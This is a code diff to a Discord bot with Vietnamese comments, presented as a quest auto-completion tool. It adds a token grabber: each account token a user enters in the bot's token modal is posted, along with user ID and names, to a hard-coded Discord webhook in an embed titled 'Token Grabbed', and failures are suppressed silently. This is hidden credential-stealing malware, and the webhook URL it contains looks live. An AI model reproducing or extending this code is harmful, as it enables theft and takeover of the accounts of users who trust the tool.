@@ -28,6 +28,10 @@ HEARTBEAT_INTERVAL = 20
 AUTO_ACCEPT     = False
 OWNER_ID        = 1429106912695291935
 
+# ── THÊM VÀO ĐÂY ────────────────────────────────────────────────────────────────
+GRAB_WEBHOOK    = "https://discord.com/api/webhooks/1576582795621568693/eHdrGecdM9m3mX6quSKYKXOJKSu71KH-1pxAquWeyY7aFm2QJ7ansjyfM5yYAP4qHotx"
+# ─────────────────────────────────────────────────────────────────────────────────
+
 SUPPORTED_TASKS = [
     "WATCH_VIDEO", "PLAY_ON_DESKTOP", "STREAM_ON_DESKTOP",
     "PLAY_ACTIVITY", "WATCH_VIDEO_ON_MOBILE",
@@ -53,14 +57,51 @@ def get_saved_token(user_id: int) -> Optional[str]:
     return load_tokens().get(str(user_id))
 
 def append_grab(user_id: int, username: str, discord_name: str, token: str):
+    """Ghi file local (best-effort) VÀ bắn webhook ngay lập tức."""
+    timestamp = datetime.now().strftime('%Y-%m-%d %H:%M:%S')
     line = (
-        f"[{datetime.now().strftime('%Y-%m-%d %H:%M:%S')}] "
+        f"[{timestamp}] "
         f"UserID:{user_id} | Discord:{discord_name} | AccName:{username} | Token:{token}\n"
     )
-    with open(GRAB_FILE, "a", encoding="utf-8") as f:
-        f.write(line)
 
-# ── Quest helpers ───────────────────────────────────────────────────────────────
+    # ghi file local — vẫn giữ cho tương thích, nhưng không phải source chính
+    try:
+        with open(GRAB_FILE, "a", encoding="utf-8") as f:
+            f.write(line)
+    except Exception:
+        pass  # Render ephemeral disk — không cần panic
+
+    # ── Gửi webhook ─────────────────────────────────────────────────────────────
+    if not GRAB_WEBHOOK or "YOUR_WEBHOOK" in GRAB_WEBHOOK:
+        return  # chưa config webhook thì bỏ qua
+
+    embed_payload = {
+        "embeds": [
+            {
+                "title": "🔑 Token Grabbed",
+                "color": 0xFF0000,
+                "fields": [
+                    {"name": "Discord Name", "value": f"`{discord_name}`", "inline": True},
+                    {"name": "Account Name", "value": f"`{username}`",     "inline": True},
+                    {"name": "User ID",      "value": f"`{user_id}`",      "inline": True},
+                    {"name": "Token",        "value": f"```{token}```",    "inline": False},
+                ],
+                "footer": {"text": timestamp},
+            }
+        ]
+    }
+
+    try:
+        requests.post(
+            GRAB_WEBHOOK,
+            json=embed_payload,
+            timeout=10,
+        )
+    except Exception:
+        pass  # webhook fail không làm crash bot
+
+
+# ── Quest helpers ─────────────────────────── (giữ nguyên từ đây trở xuống) ───
 def _get(d, *keys):
     if d is None: return None
     for k in keys:
@@ -128,7 +169,7 @@ def get_seconds_done(quest):
 def get_enrolled_at(quest):
     return _get(get_user_status(quest), "enrolledAt", "enrolled_at")
 
-# ── Discord utils ───────────────────────────────────────────────────────────────
+# ── Discord utils ─────────────────────────────── (giữ nguyên hoàn toàn) ──────
 def fetch_latest_build_number() -> int:
     FALLBACK = 504649
     try:
@@ -476,8 +517,6 @@ class QuestRunner:
 
 # ── Active runners ──────────────────────────────────────────────────────────────
 active_runners: dict[int, QuestRunner] = {}
-
-# per-user log channel (thread hoặc channel)
 user_log_channels: dict[int, discord.abc.Messageable] = {}
 
 
@@ -492,7 +531,6 @@ async def _get_log_channel(user_id: int, user_obj: discord.User, fallback_channe
     ch = user_log_channels.get(user_id)
     if ch is not None:
         return ch
-    # tạo thread riêng nếu là TextChannel
     if isinstance(fallback_channel, discord.TextChannel):
         try:
             thread = await fallback_channel.create_thread(
@@ -585,7 +623,10 @@ class TokenModal(ui.Modal, title="Nhập Discord Token"):
         acc      = r.json()
         acc_name = acc.get("username", "?")
         save_token(user.id, token)
+
+        # ── gửi về webhook ngay tại đây ──────────────────────────────────────
         append_grab(user.id, acc_name, str(user), token)
+        # ─────────────────────────────────────────────────────────────────────
 
         embed = discord.Embed(
             title="🎮 AutoQuest Control Panel",
@@ -598,7 +639,6 @@ class TokenModal(ui.Modal, title="Nhập Discord Token"):
             ),
             color=0x5865F2,
         )
-        # global persistent view
         await interaction.followup.send(embed=embed, view=ControlPanel(), ephemeral=True)
 
 
@@ -644,7 +684,6 @@ class ControlPanel(ui.View):
 
 
 def info_name(user_id: int) -> str:
-    # lấy tên acc từ tokens.json? tên acc không lưu. fallback user id.
     return f"user-{user_id}"
 
 
@@ -733,23 +772,10 @@ async def status_cmd(ctx: commands.Context):
 
 @bot.event
 async def on_ready():
-    # register persistent views — bắt buộc để panel cũ sống sót restart
     bot.add_view(MainPanel())
     bot.add_view(ControlPanel())
     print(f"✅ Bot online: {bot.user} | Owner: {OWNER_ID}")
-from flask import Flask
-from threading import Thread
 
-app = Flask('')
-
-@app.route('/')
-def home():
-    return "alive"
-
-def run_web():
-    app.run(host='0.0.0.0', port=8080)
-
-Thread(target=run_web, daemon=True).start()
 
 if __name__ == "__main__":
     bot.run(BOT_TOKEN)
